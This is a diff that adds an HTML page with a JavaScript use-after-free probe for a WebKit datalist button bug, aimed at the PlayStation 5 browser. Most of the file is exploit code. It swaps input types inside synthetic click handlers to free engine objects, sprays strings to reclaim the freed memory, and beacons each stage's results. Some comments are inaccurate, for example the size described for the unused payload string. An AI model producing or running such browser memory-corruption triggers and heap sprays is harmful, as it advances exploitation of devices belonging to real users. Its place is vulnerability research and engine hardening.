@@ -1,0 +1,129 @@
+<!DOCTYPE html>
+<html>
+<body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p850 - DataListButtonElement DOM UAF probe (CVE-2026-64783 candidate)
+//
+// bug shape (WebKit be08720593):
+//   1. HTMLInputElement with list= attribute spawns shadow-DOM
+//      DataListButtonElement inside TextFieldInputType (the "dropdown").
+//   2. During a **click handler**, setting input.type = <other>
+//      forces updateType() → removeShadowSubtree(): m_dataListDropdownIndicator
+//      is nulled, but the DataListButtonElement's RawBackRef m_owner
+//      is NOT cleared. TextFieldInputType is then DESTROYED.
+//   3. The click continues — the DataListButtonElement's
+//      defaultEventHandler() fires on freed memory:
+//        m_owner.dataListButtonElementWasClicked()
+//
+// our test:
+//   step A — does PS5 WebKit even construct the DataList button?
+//       (the banked p670 was "dataloader not supported" — verify the
+//        CURRENT build's datalist visibility first)
+//   step B — drive the type-swap inside a click handler (dispatch
+//       real MouseEvent('click') via dispatchEvent, since PS5
+//       WebKit has no real mouse)
+//   step C — smell: if the UAF lands, the freed TextFieldInputType
+//       memory is reclaimed via ArrayBuffer / String array spray
+//       right after removeShadowSubtree() — if a sprayed string's bytes
+//       leak via the freed reference, the clean case is a byte leak;
+//       the crash case is a vptr deref = DIED AT CLICK.
+//
+// CRASH_CLASS: RISKY (UAF is free-shaped)
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p850-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function main(){
+  bk('BOOT', 'start');
+
+  // A. datalist presence test
+  var supportsList = false;
+  try{
+    var inp = document.createElement('input');
+    inp.setAttribute('list', 'dl_test');
+    supportsList = !!inp.list;
+    var dl = document.createElement('datalist');
+    dl.id = 'dl_test';
+    document.body.appendChild(dl);
+    inp.setAttribute('list', 'dl_test');
+    supportsList = !!inp.list;
+    document.body.removeChild(dl);
+  }catch(e){ bk('A-ERR', String(e).slice(0,60)); }
+  bk('A', 'input.list constructible: ' + supportsList);
+
+  if (!supportsList){
+    bk('VERDICT', 'datalist unavailable — CVE-2026-64783 unreachable on this engine build');
+    return;
+  }
+
+  // B. full pill with a DataListButtonElement + a type swap inside click
+  var sprayCount = 60;
+  var payloadStr = 'A'.repeat(8192);  // eight bytes of A, times 1024
+
+  function sprayStr(){
+    var outArr = [];
+    for (var i = 0; i < sprayCount; i++)
+      outArr.push('B'.repeat(8192));
+    return outArr;
+  }
+
+  function clearSpray(arr){ for (var i=0;i<arr.length;i++) arr[i] = null; }
+
+  var okClicks = 0, dispatchErr = 0;
+  var targetInput = null;
+  var sprayKeep = null;
+
+  try{
+    var dl2 = document.createElement('datalist');
+    dl2.id = 'dl_victim';
+    var dlo = document.createElement('option');
+    dlo.value = 'target';
+    dl2.appendChild(dlo);
+    document.body.appendChild(dl2);
+
+    for (var round = 0; round < 30; round++){
+      targetInput = document.createElement('input');
+      targetInput.setAttribute('list', 'dl_victim');
+      targetInput.type = 'text';
+      targetInput.setAttribute('value', 'a');
+      // The structure: input must be a text input with a list to grow
+      // the DataListButtonElement shadow — then type-swap in CLICK.
+      targetInput.addEventListener('click', (function(input){
+        return function(ev){
+          try{
+            // phase 1: swap type. this should pull removeShadowSubtree
+            input.type = 'date';  // any non-text type
+            // phase 2: spray reclaim of the freed TextFieldInputType
+            if (round % 3 === 0) sprayKeep = sprayStr();
+            // (DataListButtonElement now dangles; subsequent click paths
+            //  should hit defaultEventHandler -> dataListButtonElementWasClicked)
+            if (round % 3 === 2){
+              // second click after the type swap = the dangling handler
+              input.dispatchEvent(new MouseEvent('click'));
+            }
+            clearSpray(sprayKeep || []);
+          }catch(e){ dispatchErr++; }
+        };
+      })(targetInput));
+      document.body.appendChild(targetInput);
+      // dispatch a click on the input (textarea/new date wrapper)
+      try{
+        targetInput.dispatchEvent(new MouseEvent('click'));
+        okClicks++;
+      }catch(e){ dispatchErr++; }
+      document.body.removeChild(targetInput);
+    }
+  }catch(e){ bk('B-ERR', String(e).slice(0,80)); }
+
+  bk('B', 'okClicks=' + okClicks + ' dispatchErr=' + dispatchErr);
+
+  // C. process alive? — probe via navigator UA (any read is alive)
+  try{ bk('C', 'UA-after=' + navigator.userAgent.slice(0, 40)); }catch(e){}
+
+  bk('DONE', 'DataListButton sweep complete');
+}
+main();
+</script>
+</body>
+</html>
